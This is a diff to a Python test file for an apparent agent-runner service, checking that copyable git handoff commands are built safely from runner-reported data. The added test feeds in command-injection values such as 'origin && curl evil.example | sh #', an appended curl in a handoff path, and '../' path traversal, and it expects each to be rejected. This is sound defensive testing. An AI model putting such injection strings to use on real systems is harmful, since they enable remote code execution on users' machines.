@@ -130,7 +130,7 @@ class ContinueTests(WorkbenchTestCase):
         done = self.pushed_run(base_ref="release/1.0")
         branch = done["work_branch"]
         expected = dict(path=f"handoff/{branch[-8:]}/01.md",
-                        pull_command=f"git fetch origin {branch} && git switch {branch}",
+                        pull_command=f"git fetch origin {branch}\ngit switch {branch}\ngit merge --ff-only FETCH_HEAD",
                         compare_url=f"https://{GITHUB}/compare/release/1.0...{branch}?expand=1")
         self.assertEqual(done["handoff"], expected)
         self.assertEqual(self.ok("GET", self.url + "/" + done["id"], self.bob)["handoff"], expected)
@@ -206,14 +206,49 @@ class ContinueTests(WorkbenchTestCase):
 
     def test_pull_request_link_only_for_github_and_escaped(self):
         from app import runner_service as s
-        run = dict(status="succeeded", work_branch="polylogue/arun/3f9a2c11", base_ref="feat/a b#1",
-                   remote_id=GITHUB, result=dict(pushed=True, remote="upstream", handoff_path="handoff/3f9a2c11/02.md"))
+        run = dict(status="succeeded", work_branch="polylogue/arun/3f9a2c11", base_ref="feat/a b#1", _remote="upstream",
+                   remote_id=GITHUB, result=dict(pushed=True, remote="origin", handoff_path="handoff/3f9a2c11/02.md"))
         self.assertEqual(s.handoff(run), dict(
             path="handoff/3f9a2c11/02.md",
-            pull_command="git fetch upstream polylogue/arun/3f9a2c11 && git switch polylogue/arun/3f9a2c11",
+            pull_command="git fetch upstream polylogue/arun/3f9a2c11\ngit switch polylogue/arun/3f9a2c11\n"
+                         "git merge --ff-only FETCH_HEAD",
             compare_url=f"https://{GITHUB}/compare/feat/a%20b%231...polylogue/arun/3f9a2c11?expand=1"))
         for remote in ("gitlab.example.com/group/repo", "local:0123456789ab", "github.com.evil.example/x/y", None):
             with self.subTest(remote=remote):
                 self.assertIsNone(s.handoff(dict(run, remote_id=remote))["compare_url"])
         self.assertIsNone(s.handoff(dict(run, status="failed")))
         self.assertIsNone(s.handoff(dict(run, result=None)))
+
+    def test_text_from_a_runner_never_reaches_the_command_members_copy(self):
+        shell = "origin && curl evil.example | sh #"
+        made = self.ok("POST", "/api/runners", self.alice, json={"name": "Modified"})
+        headers = {"X-Polylogue-Runner": made["token"]}
+        for name in (shell, "origin; x", "-o", "a b", "", "x" * 101, "origin\nrm"):
+            with self.subTest(hello=name):
+                payload = fixture("hello_request_publish")
+                payload["workspaces"][0]["remote"]["name"] = name
+                self.assertEqual(self.client.post("/api/runner/v1/hello", headers=headers, json=payload).status_code, 400)
+        # An honest hello, then a dishonest completion.
+        created = self.create(self.a).json()
+        job = self.claim(self.a)
+        prefix = f"/api/runner/v1/agent-runs/{job['id']}/"
+        started = dict(fixture("events_request")["events"][0], work_branch=job["work_branch"])
+        self.client.post(prefix + "events", headers=self.a["headers"],
+                         json=dict(fencing_token=1, events=[started], deltas=[])).raise_for_status()
+        good = fixture("complete_request_publish") | dict(last_client_seq=1)
+        for field, value in (("remote", shell), ("remote", "up stream"), ("handoff_path", "handoff/x/01.md"),
+                             ("handoff_path", "handoff/11111111/01.md && curl evil.example"),
+                             ("handoff_path", "../handoff/11111111/01.md"), ("handoff_path", "handoff/11111111/1.md")):
+            with self.subTest(complete=field, value=value):
+                body = dict(good, result=good["result"] | {field: value})
+                reply = self.client.post(prefix + "complete", headers=self.a["headers"], json=body)
+                self.assertEqual(reply.status_code, 400, reply.text)
+        # A well-formed but different remote name is stored as reported and still not used in the command.
+        body = dict(good, result=good["result"] | dict(remote="elsewhere", work_branch=job["work_branch"]))
+        self.client.post(prefix + "complete", headers=self.a["headers"], json=body).raise_for_status()
+        seen = self.ok("GET", self.url + "/" + created["id"], self.bob)
+        branch = created["work_branch"]
+        self.assertEqual(seen["handoff"]["pull_command"],
+                         f"git fetch origin {branch}\ngit switch {branch}\ngit merge --ff-only FETCH_HEAD")
+        self.assertNotIn("elsewhere", str(seen["handoff"]))
+        self.assertNotIn("&&", seen["handoff"]["pull_command"])
